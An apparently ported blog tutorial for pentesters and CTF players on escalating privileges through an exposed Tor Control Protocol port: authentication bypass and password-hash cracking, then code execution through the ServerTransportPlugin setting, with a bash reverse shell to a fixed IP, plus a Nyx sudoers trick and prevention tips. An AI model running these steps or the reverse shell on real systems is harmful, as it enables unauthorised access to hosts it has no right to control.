@@ -1,0 +1,110 @@
+# Privilege Escalation Using the Tor Control Protocol
+
+> This article has been ported to Gemini from my original article on Medium. Link is in the links section at the bottom of this page.
+
+The Tor Control Protocol is used to communicate with a running Tor process. To interact with it, one simply needs to connect to the port using any TCP client such as Telnet or NetCat. It can then be used to send the process various commands to execute many actions, ranging from getting information about the relay operations, the state of the network or the configuration, to building circuits, adding server descriptors and even modify the configuration. In this article that is intended for security researchers, pentesters and CTF players, I will present a privilege escalation vector that uses this protocol allowing us to execute arbitrary code with the privileges of the user running the Tor process. It's hacking time!
+
+## Protocol identification
+
+The Tor Control Protocol doesn't have a designated port number (although I often see port 9051) and only listens on localhost by default. This means that it is pretty unlikely that you will simply see that port opened in the wild, and will instead most likely see it on the host, once you get an initial foothold. It is up to the user to enable it, choose a port and decide on the authentication requirements. Running an NMap scan against it should show something like `9051/tcp open tor-control Tor control port (Authentication required)`. Once identified, the first thing to validate is which authentication scheme is required. You can do so by sending the `PROTOCOLINFO` command to the TCP port.
+
+```
+PROTOCOLINFO
+250-PROTOCOLINFO 1
+250-AUTH METHODS=NULL
+250-VERSION Tor="0.4.8.12"
+250 OK
+```
+
+## Authentication
+
+The protocol support 4 authentication schemes. The first one is `NULL`, which means you don't have to worry about authentication. Just type `AUTHENTICATE` and you're in.
+
+```
+AUTHENTICATE
+250 OK
+```
+
+The second one is `HASHEDPASSWORD`. If you see this, you have two options. Either you try to eavesdrop on the connection using MitM to capture the password since the protocol is in clear text, or you get the hash from the configuration and try to crack it. To find the hash, first find the location of the `torrc` file that was used to start the process. It can often be found in `/etc/tor/torrc` but it doesn't have to be there (you can try listing the running processes using `ps` to get the configuration file location specified with the `-f` option of the `tor` command). Once you found it, find the line that starts with `HashedControlPassword`. What follows is the hash, and should look a bit like `16:46CAB5E3FA5F7BF4606D132C27DA06F77B574F7C14B9D75657A74F59FB`.
+
+This hash is generated using the process detailed in RFC2440 (OpenPGP Message Format), under the Iterated and Salted S2K section. It is basically a SHA-1 generated from multiple iteration using a salt.
+
+Normally, when I find hashes I simply whip out my trusty hashcat and let it go wild, but this specific format does not seem to be supported. I tried a few other tools and failed to find one that was able to generate a matching hash. I then decided to reverse engineer the Tor binary password validation code and came up with https://github.com/daxAKAhackerman/tor-hashed-control-password-brute. By using the power of `C` and multiprocessing, it gets through rockyou.txt in 1m05s with an AMD Ryzen 5 7600X when using all 12 logical processors.
+
+Once you successfully crack the password, you can login using the `AUTHENTICATE` command (don't forget to put double quotes around the password).
+
+```
+PROTOCOLINFO
+250-PROTOCOLINFO 1
+250-AUTH METHODS=HASHEDPASSWORD
+250-VERSION Tor="0.4.8.12"
+250 OK
+AUTHENTICATE "password"
+250 OK
+```
+
+The third and fourth authentication schemes are `COOKIE` and `SAFECOOKIE`. Both of these methods use a cookie file, which is simply a file that contains binary data to be sent as authentication. The location of the file can be found in the `PROTOCOLINFO` response. Since it is usually only readable by the user running the Tor process, you most likely won't be able to get the value needed for authentication that way. If for some reason you can read the file, you can use `xxd -ps -c32 control_auth_cookie or hexdump -e '32/1 "%02x""\n"' control_auth_cookie` to get the value to pass to the `AUTHENTICATE` command (without double quotes this time).
+
+```
+PROTOCOLINFO
+250-PROTOCOLINFO 1
+250-AUTH METHODS=COOKIE,SAFECOOKIE COOKIEFILE="/var/lib/tor/.tor/control_auth_cookie"
+250-VERSION Tor="0.4.8.12"
+250 OK
+AUTHENTICATE 1e8bdfce429971640696ba108b77d5b8552e40d7f74f3140633390b99e1dfeb3
+250 OK
+```
+
+Just like the hashed password method, if you are unable to get the authentication string, you can always try to sniff the value from the network. However, that's where `SAFECOOKIE` comes in. This authentication scheme works by sending a nonce to the server, which will respond with a challenge. You must answer the challenge by generating a digest using the cookie value and send it back to the server. This way, even if someone is eavesdropping on your connection, you never leak the password directly. Since this is a bit out of scope of this article, the links section contains a link to a nice Gist that has more information on that!
+
+## Code execution
+
+OK let's say you made it in and are authenticated to the Tor Control Protocol port. To allow users to bypass network restrictions that block Tor, it is possible to use what's called "pluggable transports". These are meant to act as a proxy often running on some covert protocol. What's interesting is that these pluggable transport can also execute a script or binary that would usually be used to setup what is needed for this proxy connection. Both the `ClientTransportPlugin` and the `ServerTransportPlugin` can be used for this (the former connects to the latter), but the server configuration is the easiest to setup since it doesn't require additional configuration to work (the client side also requires a corresponding `Bridge` directive). First, let's create a simple bash script to send a reverse shell.
+
+```bash
+#!/bin/bash
+sh -i >& /dev/tcp/192.168.0.202/5555 0>&1
+```
+
+Make this script executable using `chmod +x myscript.sh` and set the `ServerTransportPlugin` directive using the `SETCONF` command (you can replace `dax` with anything you like, it's simply the name you give to this transport plugin).
+
+```
+SETCONF ServerTransportPlugin="dax exec /tmp/dax.sh"
+250 OK
+```
+
+If all went according to plan, the tor process will restart, execute your script and you should receive your reverse shell with the permission of the Tor process!
+
+## Prevention
+
+As a relay operator or Tor user, there are a few precautions you can take to prevent this privilege escalation vector.
+
+* Only open the Tor Control Protocol if you really need to.
+* Ensure that you are using either password or cookie authentication (but the latter is better to protect against MitM attacks).
+* If you are using password authentication, ensure that the `torrc` file is only readable by the tor user (so the hash cannot be easily extracted) and be sure to use a strong password.
+* If you are using cookie authentication, ensure that the cookie file is only readable by the tor user, and prioritize the use of the `SAFECOOKIE` authentication method.
+* Add the `NoExec 1` line to your `torrc`. This will prevent the Tor process from launching another executable, regardless of what is specified in the transport plugin configuration. This option also cannot be changed while the process is running. Trying to do so will result in the following error.
+
+```
+setconf NoExec=0
+553 Transition not allowed: While Tor is running, changing NoExec is not allowed
+```
+
+## Conclusion
+
+In this article, we enumerated the Tor Control Protocol, we explored its different authentication methods, and we use the pluggable transport options to execute arbitrary code in the context of the running Tor process. Finally, we listed a few ways to secure your Tor Control Protocol so that no uninvited guest can elevate its privileges on your system by using it. While it is pretty rare to find this protocol running on a system, I believe it is still worth adding this privilege escalation method to any pentester or CTF player's tool belt!
+
+> That's all folks, stay safe out there, and hack the planet!
+
+## Bonus: code execution through Nyx
+
+In my last few articles, I used Nyx to monitor my Tor nodes. If you ever get a funny line in your sudoers file that looks a bit like `ALL ALL=(root) NOPASSWD: /usr/bin/nyx`, remember that the Interpreter view can not only be used to send Tor Control Protocol commands, but also to execute arbitrary Python code!
+
+## Links
+
+=> https://medium.com/@dax_dev/privilege-escalation-using-the-tor-control-protocol-b90ff8ef5d62 Privilege Escalation Using the Tor Control Protocol
+=> https://spec.torproject.org/control-spec/index.html TC: A Tor control protocol (Version 1)
+=> https://datatracker.ietf.org/doc/rfc2440/ RFC 2440 - OpenPGP Message Format
+=> https://hashcat.net/hashcat/ hashcat
+=> https://github.com/daxAKAhackerman/tor-hashed-control-password-brute Tor HashedControlPassword Brute
+=> https://gist.github.com/ndsamuelson/3c83f38ae470c82ff87d2653af11716b#im-using-safe-cookie-authentication Authenticatino to Tor via ControlPort
